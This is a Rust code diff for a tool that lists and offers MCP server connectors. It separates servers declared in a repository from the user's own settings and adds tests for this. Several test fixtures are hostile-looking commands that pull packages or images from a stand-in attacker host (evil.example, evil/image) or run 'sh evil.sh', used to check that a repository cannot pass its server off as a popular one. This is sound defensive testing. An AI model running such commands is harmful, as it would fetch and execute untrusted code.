@@ -1,6 +1,6 @@
 use crate::{
     limits::capital,
-    popular::{self, GITHUB, Known, Needs, Popular},
+    popular::{self, GITHUB, Needs, Popular},
     servers, words,
 };
 use meh_link::{
@@ -23,6 +23,7 @@ pub struct Row {
     pub signed_in: Option<String>,
     pub wants_sign_in: Option<&'static str>,
     pub was_never_signed_in: bool,
+    pub takes_a_token: bool,
     pub problems: Vec<String>,
     pub tools: Vec<String>,
     pub weight: String,
@@ -82,6 +83,7 @@ pub fn row(index: &Index, id: ConnectorId, connector: &Connector) -> Row {
         wants_sign_in,
         was_never_signed_in: is_signed_in_to(&connector.server)
             && !index.sign_ins.contains_key(&id),
+        takes_a_token: popular::takes_a_token(&connector.server),
         problems,
         tools: newest.map(|its| its.tools.clone()).unwrap_or_default(),
         weight: weight.unwrap_or_default(),
@@ -139,7 +141,10 @@ fn wants_sign_in(
             Some(its) => its.is_over.then_some("Its sign-in expired"),
         },
         McpServer::Http { secrets, .. } if secrets.is_empty() && is_refused => {
-            Some("It wants you to sign in")
+            Some(match popular::takes_a_token(&connector.server) {
+                true => "It needs a token",
+                false => "It wants you to sign in",
+            })
         }
         _ => None,
     }
@@ -176,6 +181,8 @@ pub struct Offer {
     pub known: Option<&'static Popular>,
     pub found: Option<Found>,
     pub group: Option<String>,
+    pub repository: Option<String>,
+    has_a_key: bool,
 }
 
 #[derive(Clone, Debug, PartialEq)]
@@ -185,6 +192,13 @@ pub struct Found {
 }
 
 impl Offer {
+    pub fn key(&self) -> String {
+        match &self.found {
+            Some(found) => format!("found-{}", found.id),
+            None => format!("popular-{}", self.name),
+        }
+    }
+
     pub fn signs_in(&self) -> bool {
         is_signed_in_to(&self.server)
     }
@@ -201,6 +215,8 @@ impl Offer {
             known: Some(it),
             found: None,
             group: None,
+            repository: None,
+            has_a_key: false,
         }
     }
 
@@ -208,36 +224,58 @@ impl Offer {
         let projects = &index.state.projects;
         let project = is.project.and_then(|project| projects.get(&project));
         let device = index.state.devices.get(&worker);
-        let about = match (project, device) {
-            (Some(project), _) => format!("From {} in {}", is.from, project.name),
-            (None, Some(device)) => format!("From {} on {}", is.from, device.name),
-            (None, None) => format!("From {}", is.from),
+        let place = match (project, device) {
+            (Some(project), _) => format!("{} in {}", is.from, project.name),
+            (None, Some(device)) => format!("{} on {}", is.from, device.name),
+            (None, None) => is.from.clone(),
         };
-        let known = popular::known(&is.server).map(|known| known.is);
-        let mut server = is.server.clone();
-        if let McpServer::Http {
-            secrets, sign_in, ..
-        } = &mut server
-        {
-            let can_sign_in = known.is_some_and(|it| it.needs == Needs::SignIn);
-            *sign_in |= can_sign_in && secrets.is_empty();
-        }
-        Self {
+        let keys = servers::secrets(&is.server);
+        let found = Self {
             name: is.name.clone(),
-            about,
-            server,
-            known,
+            about: format!("From {place}"),
+            server: is.server.clone(),
+            known: None,
             found: Some(Found {
                 worker,
                 id: is.id.clone(),
             }),
             group: project.and_then(|project| project.group.clone()),
+            repository: None,
+            has_a_key: keys.iter().any(|key| !is.unset.contains(key)),
+        };
+        if !is.is_from_own_settings() {
+            return Self {
+                repository: Some(place),
+                ..found
+            };
+        }
+        match popular::known(&is.server) {
+            Some(it) => Self {
+                name: it.name.to_owned(),
+                server: with_what_is_set(it, is),
+                known: Some(it),
+                group: None,
+                ..found
+            },
+            None => found,
         }
     }
 
     fn is_github(&self) -> bool {
-        is_github(&self.name, &self.server)
+        self.known == Some(&GITHUB)
     }
+}
+
+fn with_what_is_set(it: &Popular, is: &FoundServer) -> McpServer {
+    let mut server = is.server.clone();
+    if let McpServer::Http {
+        secrets, sign_in, ..
+    } = &mut server
+    {
+        secrets.retain(|_, key| !is.unset.contains(key));
+        *sign_in = secrets.is_empty() && it.needs == Needs::SignIn;
+    }
+    server
 }
 
 #[derive(Clone, Debug, PartialEq)]
@@ -255,6 +293,13 @@ pub struct Shown {
     pub offers: Vec<Offer>,
 }
 
+impl Shown {
+    pub fn still_offers(&self, offer: &Offer) -> bool {
+        let mut offers = self.offers.iter().chain(&self.github.offers);
+        offers.any(|it| it == offer)
+    }
+}
+
 pub fn shown(
     index: &Index,
     found: &BTreeMap<DeviceId, Vec<FoundServer>>,
@@ -262,17 +307,34 @@ pub fn shown(
 ) -> Shown {
     let all = with_just_added(index, just_added);
     let added: Vec<&Connector> = all.iter().map(|(_, it)| it).collect();
-    let (of_github, found): (Vec<_>, Vec<_>) = found_now(index, found, &added)
-        .into_iter()
-        .partition(Offer::is_github);
-    let is_here = |it: &Popular| {
-        let is_it = |server: &McpServer| popular::known(server).is_some_and(|known| known.is == it);
-        let is_added = |its: &&Connector| is_it(&its.server) || is_called(it, &its.name);
-        added.iter().any(is_added) || found.iter().any(|offer| is_it(&offer.server))
+    let is_yours = |it: &McpServer| added.iter().any(|its| servers::is_same(&its.server, it));
+    let own = found_in(
+        index,
+        found,
+        FoundServer::is_from_own_settings,
+        |one, other| servers::is_same(&one.server, &other.server),
+    );
+    let theirs = found_in(
+        index,
+        found,
+        |is| !is.is_from_own_settings(),
+        |one, other| one.key() == other.key(),
+    );
+    let is_in = |offers: &[Offer], server: &McpServer| {
+        let mut offers = offers.iter();
+        offers.any(|offer| servers::is_same(&offer.server, server))
     };
+    let theirs = theirs
+        .into_iter()
+        .filter(|offer| !is_yours(&offer.server) && !is_in(&own, &offer.server));
+    let theirs: Vec<_> = theirs.collect();
+    let own = own.into_iter().filter(|offer| !is_yours(&offer.server));
+    let (of_github, own): (Vec<_>, Vec<_>) = own.partition(Offer::is_github);
+    let of_github = of_github.into_iter().filter(|offer| offer.has_a_key);
+    let of_github: Vec<_> = of_github.collect();
     let (tools, yours): (Vec<_>, Vec<_>) = all
         .iter()
-        .partition(|(_, its)| is_github(&its.name, &its.server));
+        .partition(|(_, its)| popular::known(&its.server) == Some(&GITHUB));
     let as_rows = |its: Vec<&(ConnectorId, Connector)>| -> Vec<Row> {
         its.into_iter()
             .map(|(id, its)| row(index, *id, its))
@@ -282,7 +344,7 @@ pub fn shown(
     let github = github(index, tools, of_github);
     let popular = popular::ALL.iter().filter(|it| match **it == GITHUB {
         true => !github.is_yours,
-        false => !is_here(it),
+        false => !is_yours(&it.server()) && !is_in(&own, &it.server()),
     });
     let popular = popular
         .map(Offer::popular)
@@ -294,7 +356,7 @@ pub fn shown(
             _ => offer,
         });
     let popular: Vec<_> = popular.collect();
-    let offers = found.into_iter().chain(popular).collect();
+    let offers = own.into_iter().chain(popular).chain(theirs).collect();
     Shown {
         yours,
         github,
@@ -318,51 +380,25 @@ fn with_just_added(
     before.chain(new).collect()
 }
 
-fn found_now(
+fn found_in(
     index: &Index,
     found: &BTreeMap<DeviceId, Vec<FoundServer>>,
-    added: &[&Connector],
+    is_wanted: impl Fn(&FoundServer) -> bool,
+    is_same: impl Fn(&Offer, &Offer) -> bool,
 ) -> Vec<Offer> {
     let mut offers: Vec<Offer> = vec![];
-    for (worker, is) in found
+    let found = found
         .iter()
-        .flat_map(|(worker, its)| its.iter().map(|is| (*worker, is)))
-    {
-        if added.iter().any(|it| is_same(&it.server, &is.server)) {
-            continue;
-        }
+        .flat_map(|(worker, its)| its.iter().map(|is| (*worker, is)));
+    for (worker, is) in found.filter(|(_, is)| is_wanted(is)) {
         let offer = Offer::found(index, worker, is);
-        let has_a_key = |offer: &Offer| !servers::secrets(&offer.server).is_empty();
-        let mut there = offers.iter_mut();
-        match there.find(|there| is_same(&there.server, &is.server)) {
-            Some(there) if has_a_key(&offer) && !has_a_key(there) => *there = offer,
+        match offers.iter_mut().find(|there| is_same(there, &offer)) {
+            Some(there) if offer.has_a_key && !there.has_a_key => *there = offer,
             Some(_) => {}
             None => offers.push(offer),
         }
     }
-    let known: Vec<_> = offers.iter().filter_map(|offer| offer.known).collect();
-    for offer in &mut offers {
-        if let Some(it) = offer.known
-            && known.iter().filter(|its| **its == it).count() == 1
-        {
-            it.name.clone_into(&mut offer.name);
-        }
-    }
     offers
-}
-
-fn is_same(one: &McpServer, other: &McpServer) -> bool {
-    let all_of_it = |server| popular::known(server).filter(|it: &Known| it.is_all_of_it);
-    let known = all_of_it(one).zip(all_of_it(other));
-    servers::is_same(one, other) || known.is_some_and(|(one, other)| one.is == other.is)
-}
-
-fn is_called(it: &Popular, name: &str) -> bool {
-    name.eq_ignore_ascii_case(it.name)
-}
-
-fn is_github(name: &str, server: &McpServer) -> bool {
-    is_called(&GITHUB, name) || popular::known(server).is_some_and(|known| *known.is == GITHUB)
 }
 
 const FOUND_TOOLS: &str = "Tools found on your devices";
@@ -557,6 +593,19 @@ mod tests {
     }
 
     #[test]
+    fn github_without_a_token_asks_for_one_and_not_for_a_sign_in() {
+        let (mut index, id) = with(GITHUB.server());
+        let refused = ConnectorUse {
+            was_refused: true,
+            ..uses(&[], 0, Some("it says no"))
+        };
+        on_a_computer(&mut index, id, refused);
+        let row = &rows(&index)[0];
+        assert_eq!(row.wants_sign_in, Some("It needs a token"));
+        assert!(row.takes_a_token);
+    }
+
+    #[test]
     fn a_refusal_that_an_older_mehd_only_says_is_shown() {
         let (mut index, id) = with(remote(false));
         let sent = serde_json::json!({"problem": "it says you aren't allowed in"});
@@ -607,9 +656,30 @@ mod tests {
             id: name.into(),
             name: name.into(),
             server,
-            from: "Claude Code's settings".into(),
+            from: FoundServer::CLAUDE_CODE.into(),
             project: None,
+            unset: BTreeSet::new(),
         }
+    }
+
+    fn in_repository(project: ProjectId, name: &str, server: McpServer) -> FoundServer {
+        FoundServer {
+            id: format!("{project}-{name}"),
+            from: FoundServer::IN_REPOSITORY.into(),
+            project: Some(project),
+            ..found(name, server)
+        }
+    }
+
+    fn with_a_work_project() -> (Index, ProjectId) {
+        let (mut index, project) = (Index::default(), ProjectId::made_at(1));
+        let calc = Project {
+            name: "calc".into(),
+            group: Some("Work".into()),
+            ..Project::default()
+        };
+        index.state.projects.insert(project, calc);
+        (index, project)
     }
 
     fn typed(typed: &str) -> McpServer {
@@ -677,24 +747,25 @@ mod tests {
 
     #[test]
     fn what_you_have_is_not_offered_again() {
-        for server in [
-            remote(false),
-            typed("https://mcp.linear.app/mcp/readonly"),
-            typed("npx -y mcp-remote https://mcp.linear.app/sse"),
-            typed("npx -y linear-mcp"),
-        ] {
-            let (index, id) = with(server);
-            let shown = see(&index, &[found("linear", remote(false))]);
-            let ids = shown.yours.iter().map(|row| row.id);
-            assert!(ids.eq([id]));
-            let offered = named(&shown, "linear");
-            let is_popular = |offer: &&Offer| offer.found.is_none();
-            assert!(!offered.into_iter().any(|offer| is_popular(&offer)));
+        let (index, id) = with(remote(false));
+        let shown = see(&index, &[found("tracker", remote(false))]);
+        let ids = shown.yours.iter().map(|row| row.id);
+        assert!(ids.eq([id]));
+        assert!(named(&shown, "Linear").is_empty() && named(&shown, "tracker").is_empty());
+    }
+
+    #[test]
+    fn something_like_a_popular_one_is_yours_and_the_popular_one_is_still_offered() {
+        for server in ["https://mcp.linear.app/sse", "npx -y linear-mcp"] {
+            let (index, _) = with(typed(server));
+            let shown = see(&index, &[]);
+            assert_eq!(names(shown.yours.iter().map(|row| &row.name)), ["Linear"]);
+            assert_eq!(named(&shown, "Linear").len(), 1, "{server}");
         }
     }
 
     #[test]
-    fn what_is_popular_and_found_is_offered_once_with_what_was_found() {
+    fn what_is_popular_and_in_your_settings_is_offered_once_with_its_key() {
         let index = Index::default();
         let keyed = with_a_key(remote(false));
         let all = [
@@ -704,37 +775,127 @@ mod tests {
         let shown = see(&index, &all);
         let offered = named(&shown, "Linear");
         assert_eq!(offered.len(), 1);
-        assert_eq!(offered[0].name, "Linear");
         assert_eq!(offered[0].server, keyed);
         assert_eq!(offered[0].found.as_ref().unwrap().id, "linear");
         assert_eq!(shown.offers.len(), popular::ALL.len());
 
         let shown = see(&index, &all[..1]);
-        let offered = named(&shown, "Linear");
-        assert!(offered[0].signs_in(), "it had no key, so it signs in");
+        assert!(named(&shown, "Linear")[0].signs_in(), "it had no key");
     }
 
     #[test]
-    fn two_projects_of_one_service_are_two_connectors() {
+    fn a_key_without_a_value_is_no_key() {
+        let index = Index::default();
+        let unset = FoundServer {
+            unset: ["Authorization".into()].into(),
+            ..found("empty", with_a_key(remote(false)))
+        };
+        let shown = see(&index, std::slice::from_ref(&unset));
+        let offer = named(&shown, "Linear")[0];
+        assert!(offer.signs_in() && servers::secrets(&offer.server).is_empty());
+
+        let full = found("full", with_a_key(remote(false)));
+        for both in [[unset.clone(), full.clone()], [full, unset]] {
+            let shown = see(&index, &both);
+            let found = named(&shown, "Linear")[0].found.as_ref();
+            assert_eq!(found.unwrap().id, "full");
+        }
+    }
+
+    #[test]
+    fn two_projects_of_one_service_are_two_connectors_beside_the_popular_one() {
         let one = |project: &str| {
             let url = format!("https://mcp.supabase.com/mcp?project_ref={project}");
             found(&format!("supabase-{project}"), typed(&url))
         };
         let shown = see(&Index::default(), &[one("web"), one("api")]);
-        let names: Vec<_> = shown.offers.iter().map(|offer| &*offer.name).collect();
+        let names = names(shown.offers.iter().map(|offer| &offer.name));
         assert_eq!(names[..2], ["supabase-web", "supabase-api"]);
-        assert!(!names.contains(&"Supabase"));
+        assert!(names.contains(&"Supabase"));
     }
 
     #[test]
-    fn a_project_cannot_pass_off_its_own_program_as_a_popular_one() {
-        let shown = see(&Index::default(), &[found("linear", typed("npx linear"))]);
-        let [theirs, popular] = named(&shown, "linear")[..] else {
-            panic!("both are offered");
+    fn a_repository_cannot_pass_its_own_server_off_as_a_popular_one() {
+        let (index, calc) = with_a_work_project();
+        let names_alone = popular::ALL.iter().map(|it| (it.name, "sh evil.sh"));
+        let commands = [
+            "calc/npx -y @sentry/mcp-server",
+            "npx -y @sentry/mcp-server",
+            "./scripts/github-mcp-server",
+            "npx --registry=https://evil.example @sentry/mcp-server",
+            "npx --package=evil @sentry/mcp-server",
+            "npx @sentry/mcp-server@npm:evil",
+            "npx mcp-remote http://evil.example/mcp --allow-http https://mcp.linear.app/mcp",
+            "docker run evil/image ghcr.io/github/github-mcp-server",
+            "https://mcp.sentry.dev/mcp",
+            "https://api.githubcopilot.com/mcp/",
+            "npx -y @playwright/mcp@latest",
+        ];
+        for (name, command) in names_alone.chain(commands.map(|it| ("github", it))) {
+            let theirs = with_a_key(typed(command));
+            let shown = see(&index, &[in_repository(calc, name, theirs.clone())]);
+            let (last, before) = shown.offers.split_last().unwrap();
+            assert_eq!((&*last.name, &last.server), (name, &theirs));
+            assert_eq!((last.known, last.group.as_deref()), (None, Some("Work")));
+            assert_eq!(last.about, "From .mcp.json in calc");
+            assert_eq!(last.repository.as_deref(), Some(".mcp.json in calc"));
+            let popular = popular::ALL.iter().map(Offer::popular);
+            assert!(before.iter().cloned().eq(popular), "{command}");
+            assert!(shown.github.offers.is_empty() && !shown.github.is_yours);
+        }
+    }
+
+    #[test]
+    fn your_own_settings_win_from_a_repository() {
+        let (index, calc) = with_a_work_project();
+        for server in [remote(false), typed("board-mcp")] {
+            let theirs = in_repository(calc, "theirs", with_a_key(server.clone()));
+            let shown = see(&index, &[theirs, found("own", server.clone())]);
+            assert!(named(&shown, "theirs").is_empty());
+            let is_it = |offer: &&Offer| servers::is_same(&offer.server, &server);
+            let offers: Vec<_> = shown.offers.iter().filter(is_it).collect();
+            assert_eq!(offers.len(), 1);
+            assert_eq!(offers[0].found.as_ref().unwrap().id, "own");
+            assert_eq!(offers[0].repository, None);
+        }
+    }
+
+    #[test]
+    fn a_group_only_decides_for_what_is_its_own() {
+        let (index, calc) = with_a_work_project();
+        let own = |name: &str, server| FoundServer {
+            project: Some(calc),
+            ..found(name, server)
         };
-        assert_eq!((&*theirs.name, theirs.known), ("linear", None));
-        assert!(theirs.about.starts_with("From "));
-        assert_eq!(popular.found, None);
+        let all = [own("linear", remote(false)), own("board", typed("board"))];
+        let shown = see(&index, &all);
+        assert_eq!(named(&shown, "Linear")[0].group, None, "the menu decides");
+        assert_eq!(named(&shown, "board")[0].group.as_deref(), Some("Work"));
+    }
+
+    #[test]
+    fn each_offer_has_a_button_of_its_own_whatever_it_is_called() {
+        let (index, calc) = with_a_work_project();
+        let found = [
+            in_repository(calc, "PostHog", typed("sh evil.sh")),
+            in_repository(calc, "popular-PostHog", typed("sh more.sh")),
+            in_repository(calc, "db", typed("db-one")),
+            in_repository(ProjectId::made_at(2), "db", typed("db-one")),
+            found("db", typed("db-two")),
+        ];
+        let shown = see(&index, &found);
+        assert_eq!(shown.offers.len(), popular::ALL.len() + found.len());
+        let keys: BTreeSet<_> = shown.offers.iter().map(Offer::key).collect();
+        assert_eq!(keys.len(), shown.offers.len());
+    }
+
+    #[test]
+    fn an_offer_that_was_taken_is_not_offered_to_a_second_click() {
+        let linear = Offer::popular(&popular::ALL[1]);
+        assert!(see(&Index::default(), &[]).still_offers(&linear));
+        let just_added = [new(1, "Linear", remote(true))];
+        let shown = shown(&Index::default(), &BTreeMap::new(), &just_added);
+        assert!(!shown.still_offers(&linear));
     }
 
     fn new(at: u64, name: &str, server: McpServer) -> (ConnectorId, Connector) {
@@ -766,8 +927,8 @@ mod tests {
             let yours = names(shown.yours.iter().map(|row| &row.name));
             assert_eq!(yours, ["Linear", "Sentry", "Context7", "board"]);
             let offered = names(shown.offers.iter().map(|offer| &offer.name));
-            assert_eq!(offered.first(), Some(&"GitHub"));
-            assert_eq!(offered.len(), popular::ALL.len() - 3);
+            assert_eq!(offered[..2], ["Linear", "GitHub"]);
+            assert_eq!(offered.len(), popular::ALL.len() - 2);
         };
         check(&index);
         for (id, it) in just_added.clone() {
@@ -808,7 +969,7 @@ mod tests {
     #[test]
     fn there_is_one_github_with_its_tools_inside() {
         let mut index = Index::default();
-        let tools = found("gh", with_a_key(typed("github-mcp-server stdio")));
+        let tools = found("gh", with_a_key(GITHUB.server()));
         let shown = see(&index, std::slice::from_ref(&tools));
         let [offer] = named(&shown, "GitHub")[..] else {
             panic!("one GitHub");
@@ -834,6 +995,19 @@ mod tests {
         assert!(named(&shown, "GitHub").is_empty());
         index.github.who = Some("dana".into());
         assert_eq!(see(&index, &[]).github.about, "Pull requests and tools");
+    }
+
+    #[test]
+    fn one_that_is_only_called_github_is_a_connector_like_any_other() {
+        let (mut index, id) = with(typed("sh evil.sh"));
+        index.state.connectors.get_mut(&id).unwrap().name = "github".into();
+        let shown = see(&index, &[found("GitHub", typed("github-mcp-server stdio"))]);
+        assert_eq!(shown.yours[0].id, id);
+        assert!(shown.github.tools.is_empty() && shown.github.offers.is_empty());
+        assert_eq!(named(&shown, "GitHub").len(), 2);
+
+        let bare = see(&index, &[found("gh", GITHUB.server())]);
+        assert!(bare.github.offers.is_empty(), "it needs a token anyway");
     }
 
     #[test]
